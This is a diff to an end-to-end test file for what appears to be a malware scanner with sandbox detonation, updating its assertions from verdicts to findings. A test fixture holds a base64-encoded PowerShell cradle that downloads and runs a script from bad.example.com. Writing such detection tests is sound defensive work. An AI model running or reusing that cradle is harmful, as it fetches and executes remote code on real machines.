@@ -1,4 +1,4 @@
-"""A whole scan, from the command line to the verdict, with every real plugin. Needs Docker."""
+"""A whole scan, from the command line to the findings, with every real plugin. Needs Docker."""
 
 import base64
 import http.client
@@ -75,9 +75,9 @@ def test_from_message_to_the_shortcut_in_its_locked_archive(tmp_path: Path) -> N
             time.sleep(0.5)
         view = json.loads(ask("GET", "/cases/1"))
         assert view["work"]["error"] == ""
-        assert view["verdict"]["result"] == "malicious"
+        assert view["summary"]["to_check"]
         # Only the archive's first try, before the password was known, saw less than everything.
-        assert view["verdict"]["not_checked"] == []
+        assert view["summary"]["not_checked"] == []
         assert "http://bad.example.com/a.ps1" in {item["value"] for item in view["indicators"]}
         names = {place["name"]: file for file in view["files"] for place in file["found"]}
         assert {"invoice.zip", "invoice.pdf.lnk", "command.cmd"} <= set(names)
@@ -113,7 +113,7 @@ def test_from_message_to_what_the_shortcut_does_in_a_sandbox(
 
     main(["scan", str(message)])
     early = case()
-    assert early["verdict"]["result"] != "malicious"
+    assert early["behaviour"] == []
     [sha256] = [f["sha256"] for f in early["files"] if f["found"][0]["name"].endswith(".lnk")]
 
     target = {"category": "file", "file": {"name": "invoice.pdf.lnk", "sha256": sha256}}
@@ -136,11 +136,11 @@ def test_from_message_to_what_the_shortcut_does_in_a_sandbox(
             ("payloadfiles/7", "application/zip", archive({"captured": program()}, b"infected")),
         ):
             cape.answers[f"/apiv2/tasks/get/{path}/"] = (200, kind, content)
-        assert main(["detonate", sha256]) == 20
+        assert main(["detonate", sha256]) in (0, 30)
         assert cape.files == [("invoice.pdf.lnk", link)]
 
     view = case()
-    assert view["verdict"]["result"] == "malicious"
+    assert view["summary"]["to_check"]
     [run] = view["detonations"]
     assert (run["state"], run["other_networks"]) == ("finished", [])
     assert {record["plugin"] for record in view["behaviour"]} == {"cape", "network-capture"}
@@ -154,7 +154,9 @@ def test_from_message_to_what_the_shortcut_does_in_a_sandbox(
 
 
 @pytest.mark.usefixtures("ready")
-def test_from_nested_archive_to_verdict(tmp_path: Path, capsys: pytest.CaptureFixture[str]) -> None:
+def test_from_nested_archive_to_findings(
+    tmp_path: Path, capsys: pytest.CaptureFixture[str]
+) -> None:
     hidden = "IEX (New-Object Net.WebClient).DownloadString('http://bad.example.com/a.ps1')"
     encoded = base64.b64encode(hidden.encode("utf-16-le")).decode()
     script = (
@@ -168,20 +170,20 @@ def test_from_nested_archive_to_verdict(tmp_path: Path, capsys: pytest.CaptureFi
 
     assert main(["doctor"]) == 0
     capsys.readouterr()
-    assert main(["scan", str(sample)]) == 20
+    assert main(["scan", str(sample)]) == 30
     text = capsys.readouterr().out
     assert "Case 0001   invoice.zip   6 files" in text
     assert "Downloads code and runs it at once" in text
     assert "! locked.zip: archive saw only a part" in text
 
-    assert main(["add-password", "1", "Winter2026!", "--json"]) == 20
+    assert main(["add-password", "1", "Winter2026!", "--json"]) == 0
     view = json.loads(capsys.readouterr().out)
-    assert view["verdict"]["not_checked"] == []
+    assert view["summary"]["not_checked"] == []
     names = {place["name"] for file in view["files"] for place in file["found"]}
     assert {"plan.txt", "readable.js", "decoded-1.txt"} <= names
     assert "http://bad.example.com/a.ps1" in {item["value"] for item in view["indicators"]}
 
-    assert main(["show", f"F-{view['verdict']['reasons_for'][0]}"]) == 0
+    assert main(["show", f"F-{view['summary']['to_check'][0]}"]) == 0
     assert "EVIDENCE  offset" in capsys.readouterr().out
     assert main(["purge", "1", "--yes"]) == 0
     assert not [path for path in (tmp_path / "home/samples").rglob("*") if path.is_file()]
